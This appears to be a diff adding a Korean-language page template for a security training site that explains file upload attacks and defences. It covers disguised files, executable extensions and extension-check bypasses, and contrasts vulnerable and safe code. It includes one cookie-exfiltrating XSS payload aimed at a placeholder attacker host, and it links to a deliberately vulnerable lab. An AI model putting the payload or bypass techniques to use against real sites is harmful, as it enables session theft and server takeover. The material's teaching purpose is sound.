@@ -1,0 +1,115 @@
+{% extends "base.html" %}
+{% block title %}{{ title }}{% endblock %}
+{% block content %}
+<div class="deep">
+<p><a class="back" href="{{ url_for('deep_index') }}">← 공격 심화 목록</a></p>
+
+<div class="deep-hero">
+  <p class="kicker">공격 심화</p>
+  <h1>{{ title }}</h1>
+  <p>{{ summary }}</p>
+  <div class="deep-chips">
+    <span class="chip sev {{ 'mid' if severity == '중간' else '' }}">심각도 {{ severity }}</span>
+    <span class="chip owasp">OWASP {{ owasp }}</span>
+  </div>
+</div>
+
+<section>
+  <h2>한눈에 보기</h2>
+  <p class="lead">파일 업로드는 공격자가 <strong>서버에 자기 파일을 올릴 수 있을 때</strong> 위험해집니다.
+     올린 파일이 그대로 <strong>HTML·스크립트로 실행</strong>되거나, 실행 가능한 형식(웹 서버에 따라 <code>.php</code>·<code>.jsp</code> 등)으로 저장되면,
+     공격자가 올린 코드가 서버나 다른 방문자의 브라우저에서 돌아갑니다.</p>
+</section>
+
+<section>
+  <h2>어떻게 동작하나</h2>
+  <p>이름이 <code>cat.png</code>라고 해서 안의 내용이 그림인 것은 아닙니다. 아래 파일은 확장자만 그림이고, 내용은 스크립트입니다.</p>
+  <code class="sqlbox">cat.png  <span class="cmt"># 이름은 그림, 내용은…</span>
+<span class="inj">&lt;script&gt;document.location='//attacker/'+document.cookie&lt;/script&gt;</span></code>
+  <p>서버가 올린 파일의 <strong>이름(확장자)만 믿거나</strong>, 내용을 <strong>그대로 브라우저에 보여 주면</strong>
+     이 스크립트가 실행됩니다. 이 실습의 취약한 버전은 올린 내용을 HTML로 그대로 그려, 저장형 XSS가 됩니다.</p>
+  <div class="callout">
+    <p>이 사이트의 업로드 실습은 올린 파일을 디스크에 저장하지 않고, 내용을 <strong>미리보기로만</strong> 그려 원리를 안전하게 체험합니다.</p>
+  </div>
+</section>
+
+<section>
+  <h2>공격 유형</h2>
+  <div class="card-grid">
+    <div class="card">
+      <h3>내용은 코드, 이름은 그림</h3>
+      <p>스크립트가 든 파일을 <code>.png</code>·<code>.jpg</code>로 올려, 내용으로 해석되게 합니다.</p>
+    </div>
+    <div class="card">
+      <h3>실행 가능한 확장자</h3>
+      <p>서버가 실행하는 형식(<code>.php</code>·<code>.jsp</code> 등)을 올려 서버에서 코드를 돌립니다.</p>
+    </div>
+    <div class="card">
+      <h3>이중 확장자·우회</h3>
+      <p><code>shell.php.png</code>, <code>shell.pHp</code>, 널 바이트 등으로 확장자 검사를 피합니다.</p>
+    </div>
+    <div class="card">
+      <h3>SVG·HTML 업로드</h3>
+      <p>SVG·HTML은 스크립트를 품을 수 있어, 열람하는 사람의 브라우저에서 실행됩니다.</p>
+      <p class="card-note">이 실습은 올린 HTML/스크립트를 그대로 그려 저장형 XSS를 재현합니다.</p>
+      <a class="tolab" href="/vulnerable/upload">→ 파일 업로드 실습</a>
+    </div>
+  </div>
+</section>
+
+<section>
+  <h2>단계별로 따라가기</h2>
+  <ol class="flow">
+    <li><span class="fl-title">올리는 곳 찾기</span><br>프로필 사진·첨부처럼 파일을 받는 기능을 찾는다.</li>
+    <li><span class="fl-title">검사 확인</span><br>확장자만 보는지, 내용(시그니처)까지 보는지, 어디에 저장되는지 살핀다.</li>
+    <li><span class="fl-title">우회 파일 제작</span><br>그림 확장자에 스크립트를 넣거나, 실행 가능한 형식으로 만든다.</li>
+    <li><span class="fl-title">실행</span><br>올린 파일 주소를 열어, 코드가 서버나 방문자 브라우저에서 돌게 한다.</li>
+  </ol>
+</section>
+
+<section>
+  <h2>실제로 생기는 피해</h2>
+  <div class="callout warn">
+    <p>· <strong>서버 장악</strong>: 실행 가능한 파일을 올려 원격 코드 실행(웹셸)</p>
+    <p>· <strong>저장형 XSS</strong>: 올린 HTML·SVG가 다른 방문자 브라우저에서 실행</p>
+    <p>· <strong>자원 악용</strong>: 거대한 파일로 디스크를 채우거나 악성 파일 배포</p>
+  </div>
+</section>
+
+<section>
+  <h2>막는 법</h2>
+  <p>확장자 하나만 믿지 말고, <strong>이름(확장자)과 내용(시그니처)을 함께</strong> 확인합니다.
+     그리고 올린 파일은 <strong>실행되지 않는 곳에</strong> 두고, 안전한 형식으로만 내려 줍니다.</p>
+  <div class="compare">
+    <div class="panel bad">
+      <h3><span class="tag">취약</span> 이름만 믿고 그대로 출력</h3>
+      <pre>f = request.files["file"]
+preview = f.read()
+# 내용을 HTML로 그대로 그림</pre>
+    </div>
+    <div class="panel good">
+      <h3><span class="tag">안전</span> 확장자 + 시그니처 확인</h3>
+      <pre>head = f.read(8)
+ext_ok = name.endswith(IMG_EXTS)
+magic_ok = head[:4] in IMG_MAGIC
+if not (ext_ok and magic_ok):
+    reject()</pre>
+    </div>
+  </div>
+  <ul class="checklist">
+    <li>확장자(허용 목록)와 파일 내용 시그니처를 <strong>둘 다</strong> 검사한다</li>
+    <li>올린 파일은 웹에서 실행되지 않는 위치에 저장한다(웹 루트 밖)</li>
+    <li>이름은 서버가 새로 정하고, 원래 확장자를 그대로 쓰지 않는다</li>
+    <li>내려 줄 때 안전한 <code>Content-Type</code>과 <code>Content-Disposition: attachment</code>를 붙인다</li>
+    <li>크기 제한을 두고, 가능하면 이미지를 다시 인코딩해 숨은 코드를 제거한다</li>
+  </ul>
+</section>
+
+<section>
+  <h2>직접 해 보기</h2>
+  <p>안전한 버전이 확장자와 시그니처를 어떻게 함께 확인하는지 코드로 보세요. (실습은 파일을 저장하지 않고 미리보기만 그립니다.)</p>
+  <a class="lab-cta" href="/vulnerable/upload">파일 업로드 실습</a>
+  <a class="lab-cta ghost" href="{{ url_for('deep_topic', key='xss') }}">XSS 심화 →</a>
+</section>
+</div>
+{% endblock %}
